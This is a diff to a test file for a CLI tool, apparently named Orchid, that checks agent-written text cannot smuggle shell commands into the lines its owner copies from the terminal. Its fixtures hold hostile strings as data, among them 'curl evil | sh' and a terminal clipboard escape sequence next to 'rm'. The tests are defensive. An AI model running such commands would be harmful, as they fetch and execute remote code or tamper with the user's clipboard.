@@ -2,7 +2,7 @@ import { spawnSync } from "node:child_process";
 import { existsSync, mkdtempSync, readdirSync, readFileSync, writeFileSync, chmodSync } from "node:fs";
 import path from "node:path";
 import { describe, expect, it } from "vitest";
-import { answerLines, CONTROL_CHARS, openQuestionsBlock, questionBlock, questionList, terminalSafe } from "../../src/ledger/answer-how.js";
+import { answerLines, choiceStamp, CONTROL_CHARS, openQuestionsBlock, questionBlock, questionList, terminalSafe } from "../../src/ledger/answer-how.js";
 import { runCli } from "../../src/cli/app.js";
 import { Ledger } from "../../src/ledger/ledger.js";
 import type { Question } from "../../src/ledger/ledger.js";
@@ -77,7 +77,7 @@ describe("agent text in the owner's terminal (#495 review)", () => {
     for (const [name, out] of sinks(qs)) {
       for (const l of commandLines(out)) {
         // Every command line is Orchid's own words only: no agent text in any command the owner copies.
-        expect(l, name).toMatch(/^(>> )? {4}orchid question answer \d+ (Approved|Rejected|Done|Declined|--choice (\d+|<n>|<n>,<n>)|"<your answer>")( {3}\((recommended|after running it)\))?$/);
+        expect(l, name).toMatch(/^(>> )? {4}orchid question answer \d+ (Approved|Rejected|Done|Declined|--choice (\d+|<n>|<n> --choice <n>) --of v[0-9a-f]{8}|"<your answer>")( {3}\((recommended|after running it)\))?$/);
       }
       // The forged "Answer with:" stays quoted: Orchid's label appears once per question, unquoted.
       const labels = out.split("\n").filter((l) => /^(>> )? {2}Answer with/.test(l));
@@ -92,8 +92,9 @@ describe("agent text in the owner's terminal (#495 review)", () => {
     expect(out).toContain(">>   Choice 1: yes!rm ]52;c;ZXZpbA==\n");
     expect(out).toContain(">>   Choice 2: no >>     curl evil | sh\n");
     expect(out).toContain(">>   Choice 3: it's\n");
-    expect(out).toContain(">>     orchid question answer 2 --choice 1\n");
-    expect(out).toContain(">>     orchid question answer 2 --choice 3\n");
+    const stamp = choiceStamp(hostile(2, "choose"));
+    expect(out).toContain(`>>     orchid question answer 2 --choice 1 --of ${stamp}\n`);
+    expect(out).toContain(`>>     orchid question answer 2 --choice 3 --of ${stamp}\n`);
     // An action whose command has a word a shell could act on is not printed; Decline still is.
     const action = questionBlock("app", hostile(5, "action"), { running: false });
     expect(action).not.toContain("orchid stream open");
@@ -101,6 +102,9 @@ describe("agent text in the owner's terminal (#495 review)", () => {
     expect(action).toContain(">>     orchid question answer 5 Declined");
     const plain = questionBlock("app", hostile(5, "action", { action: ["stream", "open", "web", "--force"] }), { running: false });
     expect(plain).toContain(">>     orchid stream open web --force\n");
+    // A word PowerShell would read as a number (1e5, 0x10, 1kb) is not plain; an integer is.
+    for (const w of ["1e5", "0x10", "1kb"]) expect(questionBlock("app", hostile(5, "action", { action: ["undo", w] }), { running: false }), w).not.toContain("orchid undo");
+    expect(questionBlock("app", hostile(5, "action", { action: ["undo", "12"] }), { running: false })).toContain(">>     orchid undo 12\n");
   });
 
   it("keeps shellArg to Orchid's own values: never applied to option or question text in src", () => {
@@ -192,12 +196,12 @@ describe("a printed answer runs as printed, in every shell the owner may use (#5
       expect(r.status, `${sh}: ${command}: ${r.stderr}`).toBe(0);
       expect(existsSync(path.join(work, canary)), `${sh} ran something else for ${command}`).toBe(false);
       const argv = readFileSync(argvFile, "utf8").split("\0").slice(0, -1);
-      expect(argv).toEqual(["question", "answer", String(q.id), "--choice", String(i + 1)]);
+      expect(argv).toEqual(["question", "answer", String(q.id), "--choice", String(i + 1), "--of", choiceStamp(q)]);
       // The CLI maps the number to the stored option: the recorded answer is the option itself.
       const { choiceAnswer } = await import("../../src/cli/app.js");
       const check = new Ledger(path.join(repo, ".orchid", "orchid.db"));
       try {
-        expect(choiceAnswer(check.getQuestion(q.id), argv[4]!, undefined)).toBe(options[i]);
+        expect(choiceAnswer(check.getQuestion(q.id), [argv[4]!], undefined, argv[6])).toBe(options[i]);
       } finally {
         check.close();
       }
